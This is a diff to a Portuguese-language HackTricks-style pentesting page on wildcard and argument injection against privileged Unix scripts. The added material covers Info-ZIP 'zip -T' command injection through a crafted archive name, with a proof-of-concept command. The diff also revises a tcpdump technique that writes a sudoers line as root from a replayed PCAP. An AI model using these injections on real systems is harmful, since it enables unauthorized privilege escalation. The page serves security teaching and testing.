@@ -2,9 +2,11 @@
 
 {{#include ../../banners/hacktricks-training.md}}
 
-> A **injeção de argumentos** por curinga (também chamado *glob*) ocorre quando um script privilegiado executa um binário Unix, como `tar`, `chown`, `rsync`, `zip`, `7z`, … com um curinga sem aspas, como `*`.  
-> Como o shell expande o curinga **antes** de executar o binário, um invasor que possa criar arquivos no diretório de trabalho pode criar nomes de arquivo que comecem com `-`, para que sejam interpretados como **opções em vez de dados**, injetando, na prática, sinalizadores arbitrários ou até mesmo comandos.<sup>[[6]](#references)</sup>
-> Esta página reúne as primitivas mais úteis, pesquisas recentes e detecções modernas de 2023 a 2025.
+> A injeção de argumentos por curingas (também chamada de *glob*) **ocorre** quando um script privilegiado executa um binário Unix como `tar`, `chown`, `rsync`, `zip`, `7z`, … com um curinga sem aspas, como `*`.  
+> Como o shell expande o curinga **antes** de executar o binário, um invasor que pode criar arquivos no diretório de trabalho pode criar nomes de arquivo iniciados por `-` para que sejam interpretados como **opções em vez de dados**, inserindo, na prática, sinalizadores arbitrários ou até comandos.<sup>[[6]](#references)</sup>
+> Esta página reúne primitivas úteis e pesquisas recentes até 2026.
+
+Para descobrir tarefas privilegiadas, consulte [cron e temporizadores do systemd](../processes-crontab-systemd-dbus/cron-and-systemd-timers.md). Para saber mais sobre a exposição do rsync específica de daemons, consulte [testes de invasão do rsync](../../network-services-pentesting/873-pentesting-rsync.md).
 
 ## <span class="translation-source-anchor" id="chown--chmod"></span>alterar o proprietário / alterar as permissões
 
@@ -107,7 +109,24 @@ Isso funciona mesmo com `-- *`, pois a interface de linha de comando do 7-Zip ac
 
 ## zip
 
-Há dois mecanismos muito práticos quando um aplicativo passa nomes de arquivos controlados pelo usuário para o `zip` (seja por meio de um curinga, seja enumerando nomes sem `--`).<sup>[[2]](#references)[[3]](#references)</sup>
+### <span class="translation-source-anchor" id="archive-name-injection-in-info-zip-zip--t"></span>Injeção por nome de arquivo no Info-ZIP `zip -T`
+
+Existe um vetor de ataque separado quando um wrapper privilegiado **testa um arquivo compactado com nome escolhido pelo atacante** com `zip -T`, mesmo que o wrapper passe esse nome como um único argumento entre aspas e nunca expanda `*`. As versões Unix afetadas do Info-ZIP interpolam o caminho do arquivo compactado no comando usado para invocar o testador. Metacaracteres de shell no **nome do arquivo** do arquivo compactado — não em uma entrada do arquivo nem em uma opção `-TT` injetada — podem então executar com a identidade do wrapper.<sup>[[19]](#references)[[20]](#references)</sup>
+
+Verifique o status dos patches do pacote instalado: a Debian corrigiu isso no `zip` 3.0-16, e as atualizações retroportadas dos fornecedores podem usar uma versão diferente. A versão do `zip` para macOS não foi afetada no relatório original.<sup>[[19]](#references)[[21]](#references)</sup>
+
+Em um diretório de teste descartável, numa versão afetada, esta prova de conceito inofensiva cria um arquivo compactado cujo nome literal contém sintaxe de shell e, em seguida, pede ao `zip -T` que o teste. O arquivo marcador demonstra que o comando do testador foi interpretado por um shell; isso **não** exige controlar o conteúdo do arquivo compactado além de criar um arquivo válido.<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+printf 'test\n' > input.txt
+zip "';id >marker;'.zip" input.txt
+zip -T "';id >marker;'.zip"
+cat marker
+```
+
+### <span class="translation-source-anchor" id="option-looking-member-filenames"></span>Nomes de arquivo de membros que parecem opções
+
+Há duas outras primitivas práticas quando um aplicativo passa nomes de arquivo controlados pelo usuário para `zip` (seja por meio de um curinga ou enumerando nomes sem `--`). Elas exigem o controle dos argumentos passados como *membros* , e não do caminho do arquivo do arquivo compactado.<sup>[[2]](#references)[[3]](#references)</sup>
 
 - RCE por meio de um gancho de teste: `-T` ativa a opção “testar arquivo compactado” e `-TT <cmd>` substitui o programa de teste por um programa arbitrário (forma longa: `--unzip-command <cmd>`). Se for possível injetar nomes de arquivos que comecem com `-`, divida as opções entre nomes distintos para que a análise das opções curtas funcione.<sup>[[2]](#references)[[3]](#references)</sup>
 
@@ -260,10 +279,10 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- Grave conteúdo arbitrário reproduzindo um PCAP preparado por meio de `-r` (por exemplo, para inserir uma linha no sudoers).<sup>[[3]](#references)[[18]](#references)</sup>
+- Gravação estruturada em PCAP, reproduzindo uma captura preparada com `-r`. A saída de `-w` inclui cabeçalhos binários de PCAP, portanto **não** permite gravação arbitrária de bytes exatos em geral. Um consumidor de texto, como o sudoers, ainda pode aceitar uma linha de payload posterior, mesmo após rejeitar o cabeçalho como sintaxe inválida; verifique o comportamento desse consumidor antes de confiar na gravação.<sup>[[3]](#references)[[18]](#references)</sup>
 
 <details>
-<summary>Crie um PCAP que contenha o payload ASCII exato e grave-o como root</summary>
+<summary>Reproduza um PCAP com uma linha do sudoers incorporada</summary>
 
 ```bash
 # On attacker box: craft a UDP packet stream that carries the target line
@@ -275,6 +294,7 @@ cat sudoers | nc -u 127.0.0.1 9001; kill %1
 sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -r sudoers.pcap -w /etc/sudoers.d/1111-aaaa \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
+# The output begins with PCAP bytes; validate the target parser before using it.
 ```
 
 </details>
@@ -288,6 +308,8 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 ```
 
 ---
+
+
 
 ## <span class="translation-source-anchor" id="references"></span>Referências
 
@@ -309,5 +331,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 - [16] [Git configuration documentation](https://git-scm.com/docs/git-config)
 - [17] [manual do `scp` do OpenBSD](https://man.openbsd.org/scp)
 - [18] [manual do tcpdump(8)](https://man7.org/linux/man-pages/man8/tcpdump.8.html)
-
+- [19] [Harry Sintonen - injeção de comandos na opção test do Info-ZIP](https://sintonen.fi/advisories/infozip-test-option-command-injection.txt)
+- [20] [oss-security - divulgação de injeção de comandos na opção test do Info-ZIP](https://www.openwall.com/lists/oss-security/2026/08/14/1)
+- [21] [Debian - correção para injeção de comandos no Info-ZIP](https://sources.debian.org/data/main/z/zip/3.0-16/debian/patches/fix-command-injection.patch)
 {{#include ../../banners/hacktricks-training.md}}
